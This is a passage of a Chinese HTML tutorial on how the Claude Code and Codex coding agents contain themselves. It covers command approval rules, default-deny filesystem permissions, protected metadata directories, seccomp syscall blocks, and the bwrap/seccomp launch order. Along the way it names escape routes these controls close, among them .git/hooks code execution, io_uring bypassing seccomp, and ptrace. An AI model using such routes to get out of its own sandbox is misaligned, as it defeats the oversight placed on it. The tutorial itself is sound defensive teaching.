+    <em>五个开关，五种敲门人：沙箱 / 命令规则 / 模型（要跑 skill）/ 模型（要提权）/ 外部 server。<strong>而关掉一道闸的后果永远是「自动拒绝」，不是「自动同意」</strong>——又一次是「默认拒绝」那条老规矩。</em>
+    <span class="src">protocol/src/protocol.rs:914 · 老类型 SandboxPolicy 在 protocol.rs:1001，新类型 PermissionProfile 在 models.rs:409</span>
+  </p>
+
+  <h4>② 命令三态（execpolicy）：Allow / Prompt / Forbidden</h4>
+  <p>
+    这一层是最直白的 allow/ask/deny，针对<strong>具体的 shell 命令</strong>：
+  </p>
+
+  <pre><code>// execpolicy/src/decision.rs:9 — 命令级三态
+pub enum Decision {
+    Allow,      // 无需审批，直接跑
+    Prompt,     // 请求批准；若 approval_policy=Never 就直接拒
+    Forbidden,  // 直接封杀
+}</code></pre>
+
+  <p>
+    一条<strong>复合命令</strong>（比如 <code>a &amp;&amp; b | c</code>——<code>&amp;&amp;</code> 是「前一条成功了才跑后一条」，<code>|</code> 是管道，也就是本页第一张表里 <code>|</code> 的第四副面孔）会被拆成多段，每段各判一个 <code>Decision</code>，然后<strong>聚合取最严</strong>——用的是 <code>.max()</code>，配合枚举的排序 <code>Allow &lt; Prompt &lt; Forbidden</code>（<code>policy.rs:366</code>；规则匹配本身在 <code>policy.rs:268</code>）。所以只要有一段是 <code>Forbidden</code>，整条就 <code>Forbidden</code>。
+    （Rust 里给 enum 派生一个「谁比谁大」的顺序，默认就按<em>声明顺序</em>来，跟 C++ 里给 <code>enum</code> 成员赋 0/1/2 再比大小是一个道理。）
+    <em>这个「取最严」的思路，和 CC 的「deny &gt; ask &gt; allow」是同一种智慧，只是一个用 <code>.max()</code>、一个用行为优先级。</em>
+  </p>
+
+  <p>
+    <code>Decision</code> 再被映射成 orchestrator 真正用的 <code>ExecApprovalRequirement</code>（<code>core/src/exec_policy.rs:269</code> 定义、<code>:326</code> 映射）：
+    <code>Forbidden→Forbidden</code>；<code>Prompt→</code> 视审批策略而定（<code>Never</code>、或 <code>Granular</code> 关了对应开关时变 <code>Forbidden</code>，否则 <code>NeedsApproval</code>）；
+    <strong><code>Allow→Skip{bypass_sandbox}</code></strong>——注意，只有当<em>每一段命令</em>都被显式 <code>Allow</code> 规则命中，才会 <code>bypass_sandbox=true</code>，即第一次执行就完全不套沙箱。这是后面「耦合处」的另一个让路点。
+  </p>
+
+  <p>
+    这些命令规则写在哪？写在 <code>.rules</code> 文件里，而且它们是<strong>真正的 Starlark 脚本</strong>。
+    <strong>Starlark 是 Python 的一个「受限方言」</strong>——语法看着就是 Python，但故意把能惹祸的东西全砍了：不能 <code>import</code>、不能写无限循环、不能读写文件、不能联网，所以一段 Starlark 脚本<em>一定会在有限步内跑完、而且除了「算出一个值」之外什么副作用都没有</em>。一句话：<em>一门能跑、但跑不飞的配置语言。</em>
+    它不是 Codex 造出来的玩具——<strong>Bazel</strong>（Google 开源的那个构建工具，作用相当于 <code>make</code> / <code>CMake</code>：描述「哪些源文件怎么编成哪些产物」）的构建脚本用的就是 Starlark，业界拿它当「可编程的配置文件」已经用了很多年。
+    <em>为什么规则要用一门语言写，而不是一张死表？因为「这条命令算不算安全」常常要看参数：<code>rg</code> 加了某个参数就能读任意文件，<code>find</code> 加了 <code>-exec</code> 就能执行命令——写成脚本才判得动这类条件。</em>
+    规则文件放在 <code>$CODEX_HOME/rules/*.rules</code>，<strong>按 config layer 叠加</strong>，还能热修改（<code>append_amendment_and_update</code>）。
+  </p>
+  <p>
+    <strong>「config layer（配置层）」是什么？</strong>Codex 的配置不是一个文件说了算，而是<em>按来源分成好几层、层层叠加</em>：低层先铺底，高层往上盖，最终生效的是叠完的结果。规则文件也吃这套——<strong>不同层里的 <code>*.rules</code> 会被合到一起生效，而不是「后一个文件把前一个整个顶掉」。</strong><br>
+    <em>这个「分层叠加」的思路，和前面 CC 那套「<code>userSettings</code> → <code>projectSettings</code> → <code>localSettings</code> → <code>flagSettings</code> → <code>policySettings</code>」是同一个套路</em>——都是「全局默认 → 项目共享 → 本地私有 → 命令行 → 企业强制」这么个从宽到严的谱系。<strong>但请注意：两边只是<em>思路</em>相同，层的名字、层数、先后顺序都是各自定义的，别把 CC 那五层直接套到 Codex 头上。</strong>本页要用到的只有一句话：<em>规则来自多个层，它们是叠加关系。</em>
+  </p>
+  <p>
+    还有个很讨喜的细节：规则文件里的 <code>match</code> / <code>not_match</code> 断言是<strong>加载期就跑的单元测试</strong>——写规则的人顺手就把「这条规则该命中什么、不该命中什么」钉死在同一个文件里。
+  </p>
+
+  <h4>③ 文件系统权限：前缀匹配 + 最具体者赢 + 默认 Deny</h4>
+  <p>
+    这一层管「哪个路径能读、能写、还是禁」。核心函数是 <code>resolve_access_with_cwd</code>。<strong>这是本页第一个完整的 Rust 函数，我们连签名带函数体一起拆</strong>（签名里的零件对着上面那张表看）。
+  </p>
+  <p>
+    <strong>但先把这段代码<em>整体要干的事</em>说清楚，不然逐行拆只会拆成一堆碎片。</strong>它其实在做一件很朴素的事，一句话：
+    <em>「手上有一张『哪个目录给什么权限』的规则表。现在给我一个具体路径，我把表里所有<strong>能盖住这个路径</strong>的规则挑出来，选其中<strong>最具体</strong>的那一条，按它说的给权限；一条都盖不住，就拒绝。」</em>
+    ——就这么回事。下面那一堆 <code>.filter</code>／<code>.max_by_key</code>／<code>.unwrap_or</code>，全都只是这句话的零件。<strong>看不懂哪个零件都不要紧，先把这句话攥住。</strong>
+  </p>
+
+  <pre><code>// protocol/src/permissions.rs:701 — 文件系统权限判定核心
+pub fn resolve_access_with_cwd(&amp;self, path: &amp;Path, cwd: &amp;Path) -&gt; FileSystemAccessMode {
+    match self.kind {
+        Unrestricted | ExternalSandbox =&gt; return FileSystemAccessMode::Write, // 不受限 → 直接给写权限
+        Restricted =&gt; {}                                                      // 受限才往下走
+    }
+    let Some(path) = resolve_candidate_path(path, cwd) else { return Deny; };  // 归一化失败就默认 Deny
+    self.resolved_entries_with_cwd(cwd).into_iter()
+        .filter(|entry| path.as_path().starts_with(entry.path.as_path()))     // 前缀匹配：路径落在哪些规则底下
+        .max_by_key(resolved_entry_precedence)  // (路径组件数, access) —— 越具体（组件越多）越优先
+        .map(|entry| entry.access)
+        .unwrap_or(FileSystemAccessMode::Deny)  // 什么都没命中 → 默认 Deny
+}</code></pre>
+
+  <p>
+    <strong>先念签名那一行</strong>：<code>pub fn</code> ＝ 对外可见的函数；<code>&amp;self</code> ＝ 这是个成员函数，且<em>只读</em>（不改成员）——C++ 里就是 <code>... resolve_access_with_cwd(...) const</code>；<code>path: &amp;Path, cwd: &amp;Path</code> ＝ 两个参数，名字在前、类型在后，<code>&amp;Path</code> ≈ <code>const Path&amp;</code>；<code>-&gt; FileSystemAccessMode</code> ＝ 返回值类型写在箭头后。
+    整句话读作：<em>「（常量成员函数）给我一个路径和当前工作目录，我告诉你这个路径能读、能写、还是禁。」</em>
+  </p>
+  <p>
+    <strong>再逐块念函数体</strong>：
+  </p>
+  <ul>
+    <li><code>match self.kind { ... }</code> 是 Rust 的<strong>模式匹配</strong>，约等于加强版 <code>switch</code>，<code>=&gt;</code> 是分支箭头（相当于 <code>case X:</code> 后面那个冒号）。</li>
+    <li><strong>第一条分支里那个 <code>|</code> ——注意，它<em>不是</em>按位或、<em>不是</em>布尔或、也<em>不是</em> TS 的联合类型。</strong>它站在 <code>match</code> 的<em>模式位置</em>，所以是<strong>「或」模式</strong>：<code>Unrestricted | ExternalSandbox =&gt; ...</code> 的意思是「这两个枚举值<em>随便命中哪个</em>，都走这条分支」。
+    C++ 里最贴切的对应就是 <code>switch</code> 里两个 <code>case</code> 落到同一段代码：<code>case Unrestricted: case ExternalSandbox: return Write;</code>。
+    <em>（这就是前面<a href="#pipe">那张「<code>|</code> 的四副面孔」表</a>的第二行，它在本页第一次真身登场。再往下三行的 <code>|entry|</code> 是第三副面孔，别混。）</em></li>
+    <li><code>let Some(path) = ... else { return Deny; };</code> 是「<strong>let-else</strong>」——尝试把结果解包成 <code>Some(path)</code>，解不出（是空值 <code>None</code>）就走 <code>else</code> 直接返回 <code>Deny</code>。
+    （<code>Option&lt;T&gt;</code> 表示「这里可能有一个 T，也可能什么都没有」，<code>Some</code>/<code>None</code> 就是「有值 / 没值」。可以把它想成一个小盒子：里面装着值，盒子上还贴着一张「到底装没装」的标签，取值之前必须先看标签。同样一件事换成 C 系的写法要分三步——调函数拿回结果、判断有没有值、确认有了才把值取出来用；Rust 把这三步压成了一行。）</li>
+    <li><strong>中间那串 <code>.filter(...).max_by_key(...).map(...).unwrap_or(...)</code> 是「链式迭代器」——这是这段代码里唯一需要慢一点的地方。</strong>
+    它的意思是：<em>把一串东西放上流水线，每一站加工一下，上一站的输出就是下一站的输入。</em>这里的流水线有四站，正好对应上面那句话的四个动作：
+      <ol>
+        <li><code>.filter(...)</code> —— <strong>筛</strong>：从所有规则条目里，只留下「路径前缀能盖住当前路径」的那些。（Python 里的 <code>filter(...)</code> 是同一个意思。）</li>
+        <li><code>.max_by_key(...)</code> —— <strong>挑</strong>：在剩下的里面挑「最大」的一条。<em>按什么算大？</em>按 <code>resolved_entry_precedence</code> 算出来的那个<strong>二元组 <code>(路径组件数, access)</code></strong>——比大小时<em>先比第一项，第一项相同才比第二项</em>（跟排序时「先按第一列排，第一列相同再按第二列排」是一回事）。所以：<strong>路径越具体（组件越多）越优先；具体程度相同时，按 <code>Deny &gt; Write &gt; Read</code> 取最严。</strong></li>
+        <li><code>.map(|entry| entry.access)</code> —— <strong>取</strong>：挑出来的是一整条规则，我们只要它的 <code>access</code> 字段。</li>
+        <li><code>.unwrap_or(Deny)</code> —— <strong>兜</strong>：万一上面一条都没挑出来（<em>没有任何规则盖得住这个路径</em>），就返回 <code>Deny</code>。</li>
+      </ol>
+      <em>注意第 2～4 站之所以要「有值 / 没值」地传来传去，是因为「挑最大」这个动作本身可能挑了个空——序列是空的时候没有最大值可挑。所以它交出来的是一个 <code>Option</code>（前面见过：可能有值、也可能没值），后面两站就一直在处理这个「可能没有」。</em>
+    </li>
+    <li><code>|entry| path.as_path().starts_with(...)</code> 里那对竖线——<strong>这是第三副面孔：闭包（lambda）的参数表</strong>。两根竖线之间是参数名，后面跟函数体。C++ 写法：<code>[&amp;](auto entry){ return ...; }</code>。<em>竖线成对夹着一个名字 ＝ lambda 参数，不是「或」。</em></li>
+    <li><code>.unwrap_or(X)</code> ＝ 「有值就用值，没值就用 <code>X</code>」。</li>
+  </ul>
+
+  <p>
+    <strong>还是觉得那一串符号在打架？把它翻成最土的写法，骨架立刻就露出来了</strong>——下面这段和上面那四行做的是<em>同一件事</em>，只是用循环写：
+  </p>
+
+  <pre><code>// 同一段逻辑，用最朴素的写法重写一遍（伪代码，只为看清骨架）
+best = 空
+for (entry : 所有规则条目) {
+    if (path 不是以 entry.path 开头) continue;              // ← .filter(...)   筛
+    if (best == 空 || 优先级(entry) &gt; 优先级(best))          // ← .max_by_key(...) 挑
+        best = entry;                                       //   优先级 = (路径组件数, access)
+}
+if (best == 空) return Deny;                                // ← .unwrap_or(Deny) 兜
+return best.access;                                         // ← .map(...)      取</code></pre>
+
+  <p>
+    <em>链式迭代器省掉的就是这个 <code>for</code> 循环和那个 <code>best</code> 临时变量。</em>读 Rust 代码时碰到长长的一串点，都可以这么在脑子里翻回一个循环——翻两次就习惯了，不用背。
+  </p>
+
+  <p>
+    <strong>所以整段逻辑就是：把所有「路径前缀能盖住当前路径」的规则挑出来，选路径组件最多、也就是最具体的那条；具体程度相同时按 <code>Deny &gt; Write &gt; Read</code> 取最严；一条都没命中就默认 <code>Deny</code>。</strong>「默认拒绝」是安全系统的正确姿态。
+    <span class="src">protocol/src/permissions.rs:118（FileSystemAccessMode）,217（FileSystemSandboxPolicy）,701,1446（resolved_entry_precedence）</span>
+  </p>
+
+  <p>
+    entries 表里的路径还能写成几个<strong>特殊 token</strong>（占位符），省得到处写死绝对路径：<code>:root</code>（整个根）/ <code>:minimal</code>（最小集）/ <code>:workspace_roots</code>（工作区根目录们）/ <code>:tmpdir</code>（系统临时目录）/ <code>:slash_tmp</code>（就是 <code>/tmp</code>）。判定时它们会先被展开成真实路径，再进上面那套前缀匹配。
+  </p>
+
+  <p>
+    这一层还硬编码了三个<strong>受保护的 metadata 目录</strong>——<em>即使父目录可写，它们也默认只读</em>：
+  </p>
+
+  <pre><code>// protocol/src/permissions.rs:28 — 三个受保护 metadata 目录
+// 防的是「改元数据给自己提权」：不直接搞破坏，而是偷偷改掉规则本身
+pub const PROTECTED_METADATA_PATH_NAMES: &amp;[&amp;str] = &amp;[
+    ".git",     // 尤其 .git/hooks，能写进去就能提权
+    ".agents",
+    ".codex",
+];</code></pre>
+
+  <p>
+    （<code>pub const NAME: &amp;[&amp;str] = &amp;[...]</code> 念作「一个对外可见的常量，内容是<em>一串只读的字符串</em>」，≈ C++ 里的一个常量字符串数组 <code>const char* NAMES[] = {".git", ".agents", ".codex"};</code>。）
+    为什么单独保护它们？因为 <code>.git/hooks</code> 里的脚本会在你下次 <code>git commit</code> 时<em>自动执行</em>——写得进去就等于拿到了代码执行权。这是一个经典的提权入口，两个项目都专门堵了它（CC 那边是把整个 bare repo 的文件 denyWrite，后面会讲）。
+    <span class="src">protocol/src/permissions.rs:23-28</span>
+  </p>
+
+  <h4>④ 平台内核沙箱</h4>
+  <p>
+    第四条就是下一大节的「防爆墙」。这里先记住一件事：在 Codex 的设计里，<strong>沙箱本身也是策略的一部分</strong>——策略不光决定「问不问」，还决定「跑起来时套哪种内核沙箱」。配置面上，老的写法是 <code>sandbox_mode</code>（三档：<code>read-only</code> / <code>workspace-write</code> / <code>danger-full-access</code>），新的写法是一张 <code>[permissions]</code> 表（<code>config/src/permissions_toml.rs:23</code>），支持 <strong>profile</strong>（＝ 一组起了名字的配置，比如「严格档」「宽松档」）用 <code>extends</code> 继承，里面写 <code>filesystem = {path: access}</code> 和 <code>network = {enabled, domains, ...}</code>。
+  </p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> 策略形态</h4>
+      <p>一套<strong>统一的规则引擎</strong>：所有工具走同一个十步管线，规则用 <code>Tool(content)</code> 字符串表达（如 <code>Bash(git commit:*)</code>），来源按 user→project→local→flag→policy 叠加，行为优先级 <strong>deny &gt; ask &gt; allow</strong>（跨所有来源）。</p>
+      <span class="src">permissions.ts:109-231,1158-1319</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> 策略形态</h4>
+      <p><strong>四条正交机制拼装</strong>：审批策略（<code>AskForApproval</code>）+ 文件系统/网络 profile + execpolicy 命令规则 + 内核沙箱，由 orchestrator 串联。命令规则是真正的 Starlark 脚本，多段命令 <code>.max()</code> 取最严。</p>
+      <span class="src">core/src/tools/orchestrator.rs:137 · config/permissions_toml.rs:23 · execpolicy/src/policy.rs:268,366</span>
+    </div>
+  </div>
+
+  <div class="key">
+    <span class="l">小结 · 策略层（两边合起来）</span>
+    <strong>同一件事，两种长法。</strong>CC 是「一个函数、十步顺序」；Codex 是「四条机制、各判各的、orchestrator 串起来」。<br>
+    但两边<em>骨子里的那条规矩一模一样</em>：<strong>多个判决碰头时，取最严的那个。</strong>CC 写成「deny &gt; ask &gt; allow」，Codex 写成 <code>.max()</code> 配上 <code>Allow &lt; Prompt &lt; Forbidden</code> 的排序——换了身衣服，还是同一个人。<br>
+    还有一条也是共识：<strong>什么规则都没命中时，默认拒绝或默认问</strong>，绝不默认放行。
+  </div>
+
+  <h2>第二层：沙箱（防爆墙）</h2>
+
+  <p>
+    现在从「跑之前的判断」跨到「跑起来之后的物理隔离」。沙箱到底在做什么？它围着那个<em>真实运行的进程</em>，用操作系统内核的三样能力搭出一个笼子：
+    <strong>① 造一个受限的文件系统视图</strong>（进程只「看得见」你允许的目录，可写的更少）、
+    <strong>② 掐断或过滤联网</strong>、
+    <strong>③ 直接禁掉一批危险 syscall</strong>。
+    这三样都由内核强制，进程在里面就算跑飞了、就算故意想越狱，也够不到笼子外面。
+  </p>
+
+  <div class="note">
+    <strong>动手拆之前，先把工具箱里的零件认一遍。</strong>下面马上要出现一张对比表，里面全是 <code>bwrap</code>、<code>seccomp</code>、<code>socat</code>、<code>WFP</code> 这种缩写。
+    它们<em>都不是这两个项目发明的</em>，全是操作系统现成的能力——<strong>先花三分钟认下来，那张表就变成大白话了</strong>。（Linux / macOS / Windows 三边的都一并讲，一个不落。）
+    <ul>
+      <li><strong>namespace（命名空间）</strong>：Linux 内核的隔离机制——把 PID、网络、挂载点这些资源给某个进程单独做一份视图，让它「看到」的系统和真实系统不一样。<em>Docker 的地基就是它。</em></li>
+      <li><strong>bind mount（绑定挂载）</strong>：把宿主机的某个目录「映射」到沙箱里的某个位置，还能指定只读还是可写。<em>粗略类比：给目录做一个可控权限的别名。</em></li>
+      <li><strong>bubblewrap（简称 <code>bwrap</code>）</strong>：Linux 上一个轻量沙箱<em>工具</em>，就是拿上面这两样（namespace + bind mount）拼出一个受限的文件系统与网络环境。<strong>粗暴理解成「一个不需要 Docker 的、进程级的轻量隔离容器」。</strong>本页里凡是「造文件系统视图」的活，Linux 上都是它干的。</li>
+      <li><strong>seccomp（读「sec-comp」）</strong>：Linux 内核的另一个功能，给一个进程装一张「<strong>syscall 过滤表</strong>」——哪些系统调用允许、哪些一律拒绝（返回错误码，或直接杀掉进程）。<br>
+      这张表是用一小段叫 <strong>BPF</strong>（Berkeley Packet Filter）的<em>字节码程序</em>写成的：不是普通脚本、也不是可执行文件，而是一段能被内核直接、安全地跑起来的极简指令。内核拿每个 syscall 的编号去这段 BPF 里走一遍，得出「放行 / 拒绝」。业界常把这一整套连读成「seccomp BPF filter」——后文的「seccomp BPF filter」「BPF 规则」都指同一张表。<br>
+      <strong>关键性质：装上以后进程自己摘不掉。</strong>所以它才配当安全边界。</li>
+      <li><strong>Seatbelt / SBPL / <code>sandbox-exec</code></strong>：macOS 那边对应的整套东西。系统自带一个命令 <code>sandbox-exec</code>，吃一份用 <strong>SBPL</strong>（Sandbox Policy Language，苹果的沙箱策略语言）写的 <code>.sbpl</code> 策略文件，按策略限制被它包住的进程能碰什么。「Seatbelt」是这套机制的旧代号。</li>
+      <li><strong>socat</strong>：一个<strong>网络中继工具</strong>（名字来自 socket cat）。它为什么会出现在沙箱里？因为受限网络模式下，bwrap 会把网络命名空间整个断开（<code>--unshare-net</code>），沙箱里的进程<em>根本联不上网</em>；这时用 socat 在命名空间内外搭一座<strong>受控的 TCP 桥</strong>（或让流量走本地代理），进程只能通过这座桥出网——于是「能连哪些域名」就变得可控了。<em>一句话：它是那个「唯一的出网小门」。</em></li>
+      <li><strong>Landlock</strong>：Linux 上另一套（较新的）文件系统访问控制机制，本来是 bwrap 的竞品。<em>本页里它基本是个历史名词</em>——Codex 的文件还叫 <code>landlock.rs</code>，但实际隔离早已换成 bwrap，一会儿会专门点破这件事。</li>
+      <li><strong>inotify</strong>：Linux 的文件系统<strong>事件监听</strong>机制——「这个目录里一有文件被创建/删除就通知我」。Codex 拿它堵一个很刁钻的洞，后面会讲。</li>
+      <li><strong>Restricted Token（受限令牌，Windows）</strong>：Windows 里每个进程都挂着一个 access token（访问令牌，记着「我是谁、有哪些权限」）。<em>受限令牌就是被砍掉大部分权限的那个版本</em>，拿它启动的进程干什么都缩手缩脚。<strong>粗略对应 Linux 上「drop 掉大部分 capability、降到低权限用户去跑」。</strong></li>
+      <li><strong>WFP（Windows Filtering Platform，Windows）</strong>：Windows 内核里做<strong>网络过滤</strong>的底层框架，系统自带的防火墙就建在它之上，能按进程、按规则放行或拦截连接。<strong>大致对应 Linux 的 netfilter/iptables。</strong></li>
+    </ul>
+    连起来就是三句话：<strong>Linux ＝ bwrap（造视图）＋ seccomp（禁 syscall）＋ socat（受控出网）；macOS ＝ <code>sandbox-exec</code> 吃一份 SBPL 策略；Windows ＝ 受限令牌（降权）＋ WFP（管网络），而且弱得多。</strong>
+    带着这三句话去看下面那张表，就没有生词了。
+  </div>
+
+  <p>
+    两个项目<strong>技术栈殊途同归</strong>——Linux 上都是 <strong>bubblewrap + seccomp</strong>，macOS 上都是 <strong>sandbox-exec（Seatbelt / SBPL）</strong>，Windows 都很弱。真正的差别是<strong>代码在谁手里</strong>：CC 全外包给一个 npm 包，Codex 自己写。
+  </p>
+
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>维度</th><th><span class="tag tag-cc">ClaudeCode</span></th><th><span class="tag tag-cx">Codex</span></th></tr>
+      </thead>
+      <tbody>
+        <tr><td>沙箱真身</td><td>外部 npm 包 <code>@anthropic-ai/sandbox-runtime</code>（本仓无 <code>node_modules</code>），本仓只有 985 行适配层 <code>sandbox-adapter.ts</code></td><td>本仓源码：<code>seatbelt.rs</code> / <code>bwrap.rs</code> / <code>landlock.rs</code> / <code>linux-sandbox</code> crate</td></tr>
+        <tr><td>Linux 底座</td><td>bwrap + socat + seccomp BPF；启动前检测 <code>bwrap</code>（<code>apt install bubblewrap</code>）/ <code>socat</code>（<code>apt install socat</code>）/ seccomp filter 三项依赖（filter 可 <code>npm install -g @anthropic-ai/sandbox-runtime</code>，或从 <code>vendor/seccomp/*</code> 拷贝并设 <code>sandbox.seccomp.bpfPath</code>/<code>applyPath</code>）</td><td>bwrap + seccomp（+ 遗留 Landlock）。独立子进程 <code>codex-linux-sandbox</code>，靠 arg0 变身重入自己。优先用系统 bwrap，否则用打包内置的（带 SHA256 校验）。WSL1 不支持</td></tr>
+        <tr><td>macOS 底座</td><td>sandbox-exec（Seatbelt），自动开 log monitor（<code>sandbox-adapter.ts:772</code>）；<code>enableWeakerNetworkIsolation</code> 会放行 <code>com.apple.trustd.agent</code>（仅 macOS）</td><td>硬编码调 <code>/usr/bin/sandbox-exec</code>（防 PATH 注入），策略 = 3 个 <code>.sbpl</code> 文件，<code>seatbelt_base_policy.sbpl</code> 以 <code>(deny default)</code> 闭合起步；写策略逐个可写根 <code>(allow file-write* (subpath ...))</code> 配 <code>(require-not ...)</code> 排除只读子路径。注释直接说抄自 Chromium 的 <code>common.sb</code></td></tr>
+        <tr><td>Windows</td><td>不支持（<code>isSupportedPlatform</code> 只认 macOS / Linux / WSL2）</td><td>Restricted Token + WFP 防火墙，默认 <code>WindowsSandboxLevel::Disabled</code>（最年轻的路径）</td></tr>
+        <tr><td>隔离级别</td><td>同机进程级（namespace + seccomp），<strong>无</strong>容器 / VM</td><td>同机进程级（bwrap = user namespace + tmpfs + bind mount），<strong>无</strong>容器 / VM</td></tr>
+        <tr><td>seccomp 硬拦哪些</td><td>在外部包里（本仓看不到）</td><td>无条件拦 <code>ptrace</code> / <code>process_vm_readv</code> / <code>process_vm_writev</code> / <code>io_uring</code> 三件套；无网模式再拦 <code>connect</code>/<code>bind</code>/<code>listen</code>/<code>socket</code>（非 <code>AF_UNIX</code>），一律返回 <code>EPERM</code></td></tr>
+      </tbody>
+    </table>
+  </div>
+  <span class="src">cc: sandbox-adapter.ts:18-22,491-547,772 · SandboxDependenciesTab.tsx:85 · sandboxTypes.ts:129 · cx: sandboxing/src/manager.rs:35,60,321 · landlock.rs:169,179 · seatbelt.rs:623 · seatbelt_base_policy.sbpl · linux-sandbox/src/bwrap.rs:234</span>
+
+  <pre><code>// sandboxing/src/landlock.rs:179 — seccomp 无条件拦截的危险 syscall
+deny_syscall(&amp;mut rules, libc::SYS_ptrace);
+deny_syscall(&amp;mut rules, libc::SYS_process_vm_readv);
+deny_syscall(&amp;mut rules, libc::SYS_process_vm_writev);
+deny_syscall(&amp;mut rules, libc::SYS_io_uring_setup);   // io_uring 能绕过 seccomp
+deny_syscall(&amp;mut rules, libc::SYS_io_uring_enter);
+deny_syscall(&amp;mut rules, libc::SYS_io_uring_register);</code></pre>
+
+  <p>
+    （<code>&amp;mut rules</code> 是 Rust 的<em>可变</em>引用，约等于 C++ 的 <code>Rules&amp;</code>（非 const 引用）——这个函数要往 <code>rules</code> 里塞东西，所以必须是可变的。）
+    这六行值得逐个念一遍，因为它们是「内核沙箱的绝对不许」清单：
+    <code>ptrace</code> 和 <code>process_vm_readv/writev</code> 能<strong>读写别的进程的内存</strong>——沙箱里的进程要是能 ptrace 到笼子外的进程，笼子就白关了；
+    <code>io_uring</code> 是较新的异步 I/O 机制，它让进程把一批 I/O 请求丢进一个<em>共享的环形队列</em>由内核异步执行，<strong>这些请求不再以常规 syscall 的形式发出</strong>——也就是说它能<em>绕过 seccomp 的过滤本身</em>（seccomp 只看得见 syscall，看不见环形队列里的东西）。所以三个 <code>io_uring_*</code> 必须无条件禁掉，否则整张 BPF 表形同虚设。
+  </p>
+
+  <p>
+    Codex 的 <code>SandboxType</code> 一共四种（<code>None</code> / <code>MacosSeatbelt</code> / <code>LinuxSeccomp</code> / <code>WindowsRestrictedToken</code>，<code>manager.rs:35</code>），<code>get_platform_sandbox()</code> 按编译目标自动选（<code>:60</code>），实际的「把命令包一层」发生在 <code>SandboxManager::transform</code>（<code>:321</code>）。
+    有个反直觉的历史遗留：文件叫 <code>landlock.rs</code>、CLI 类型叫 <code>LandlockCommand</code>，但注释白纸黑字写「bubblewrap 现在才是默认的文件系统沙箱，Landlock 只是遗留的 fallback / 参考实现」——<strong>Landlock 这名字名存实亡</strong>，实际文件系统隔离全靠 bwrap。读代码时别被名字带跑。
+  </p>
+
+  <h4>Codex 最值得记的一手：两段式 arg0 重入</h4>
+  <p>
+    Codex 的 Linux 沙箱有个精巧的启动顺序，值得单独画张图。难点在于两个内核机制<strong>顺序不能反</strong>。为什么不能反？得把 <code>setuid</code> 和 <code>no_new_privs</code> 这两样各自讲透一点，否则「顺序铁律」就只能死记结论：
+  </p>
+  <ul>
+    <li><strong><code>setuid</code>（临时提权）到底在做什么。</strong>Linux 允许给一个可执行文件打一个特殊标记，叫 setuid 位。<em>谁运行这个文件，跑起来的进程就临时顶着「文件属主」的身份，而不是运行者本人的身份。</em>而属主通常是 root——所以效果就是：一个普通用户去跑它，进程当场拿到 root 权限。<code>sudo</code>、还有 <code>passwd</code>（改密码要写系统里的口令文件）都是靠这个机制工作的。<strong>它是普通用户合法地干一件「本来只有 root 能干的事」的常规途径。</strong></li>
+    <li><strong>bwrap 为什么非它不可。</strong>bwrap 要干的活是「新建一组 namespace、把宿主机的目录按只读/可写重新挂一遍」——而<em>挂载（mount）本身就是内核里的特权操作</em>，普通用户没资格做。所以很多发行版把 <code>bwrap</code> 装成一个 setuid-root 的程序：它启动的一瞬间借到 root 权限，把笼子搭好，随即把身份降回普通用户，再在笼子里跑你的命令。<strong>笼子正是借着这一下临时提权搭起来的。</strong></li>
+    <li><strong><code>no_new_privs</code> 是一道单向闸。</strong>进程可以给自己拉下这道闸，一旦拉下，内核就承诺「<em>这个进程、以及它此后 exec 出来的所有子孙，永远不可能获得比现在更多的权限</em>」。直接后果就是：<strong>setuid 位从此彻底失效</strong>——你再去 exec 一个 setuid-root 的程序，它也只能以你当前这个普通身份跑。<br>
+    而装 seccomp 过滤表<em>必须</em>先拉这道闸（内核的硬性要求：非 root 进程想装过滤器，就得先承诺不再提权）。这个要求本身也讲得通——否则一个进程完全可以先给自己装一张「网开一面」的过滤表，再 exec 一个 setuid-root 程序把权限提上去，seccomp 反倒成了帮凶。</li>
+  </ul>
+  <p>
+    <strong>死结就在这里</strong>：seccomp 要求先关掉 setuid，而 bwrap 恰恰依赖 setuid。<em>先装 seccomp，bwrap 就废了；可要是先跑 bwrap，seccomp 又还没装上。</em>
+    Codex 的解法是把这两件事拆到<em>前后两个进程</em>里，让<strong>同一个二进制先当外层、再重入自己当内层</strong>：
+  </p>
+
+  <figure>
+    <svg viewBox="0 0 800 250" role="img" aria-label="Codex 两段式 arg0 重入：先 bwrap 后 seccomp">
+      <defs>
+        <marker id="a3" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+      <g class="arrow">
+        <path d="M186 70 L226 70" marker-end="url(#a3)"/>
+        <path d="M470 70 L510 70" marker-end="url(#a3)"/>
+      </g>
+
+      <rect class="box-cx" x="28" y="44" width="158" height="52" rx="6"/>
+      <text class="lbl-cx" x="107" y="66" text-anchor="middle">同一个二进制</text>
+      <text class="cap" x="107" y="84" text-anchor="middle">codex-linux-sandbox</text>
+
+      <rect class="box-cx" x="226" y="34" width="244" height="72" rx="6"/>
+      <text class="lbl-cx" x="348" y="55" text-anchor="middle">① 外层：跑 bwrap，建文件系统视图</text>
+      <text class="cap" x="348" y="74" text-anchor="middle">--unshare-user/pid/net</text>
+      <text class="cap" x="348" y="90" text-anchor="middle">--ro-bind / /   --bind &lt;root&gt;   （依赖 setuid）</text>
+
+      <rect class="box-hi" x="510" y="34" width="262" height="72" rx="6"/>
+      <text class="lbl-hi" x="641" y="55" text-anchor="middle">② 内层：装 no_new_privs + seccomp</text>
+      <text class="cap" x="641" y="74" text-anchor="middle">在沙箱视图内才装过滤器</text>
+      <text class="cap" x="641" y="90" text-anchor="middle">最后 execvp 真命令</text>
+
+      <path class="arrow dashed" d="M348 106 L348 150 Q348 162 360 162 L628 162 Q641 162 641 150 L641 108" marker-end="url(#a3)"/>
+      <text class="cap" x="494" y="182" text-anchor="middle">arg0 重入：把自己（current_exe）当内层命令，加 --apply-seccomp-then-exec 再跑一次</text>
+      <text class="cap" x="400" y="220" text-anchor="middle">顺序铁律：no_new_privs 会禁 setuid，而 bwrap 依赖 setuid —— 所以必须先 bwrap（外层）后 seccomp（内层）</text>
+    </svg>
